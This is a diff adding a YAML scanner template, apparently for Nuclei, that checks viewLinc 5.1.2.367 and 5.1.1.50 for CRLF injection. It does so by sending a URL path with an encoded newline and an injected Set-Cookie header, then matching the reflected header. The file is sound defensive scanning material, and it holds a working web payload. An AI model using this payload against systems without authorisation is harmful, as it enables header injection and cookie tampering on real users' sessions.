@@ -1,0 +1,26 @@
+id: viewlinc-crlf-injection
+info:
+  name: viewLinc 5.1.2.367 - Carriage Return Line Feed Attack
+  severity: low
+  tags:
+  - crlf
+  - viewlinc
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/%0ASet-Cookie:crlfinjection=crlfinjection'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: header
+    condition: and
+    words:
+    - 'Server: viewLinc/5.1.2.367'
+    - 'Set-Cookie: crlfinjection=crlfinjection'
+  - type: word
+    part: header
+    condition: and
+    words:
+    - 'Server: viewLinc/5.1.1.50'
+    - 'Set-Cookie: crlfinjection=crlfinjection'
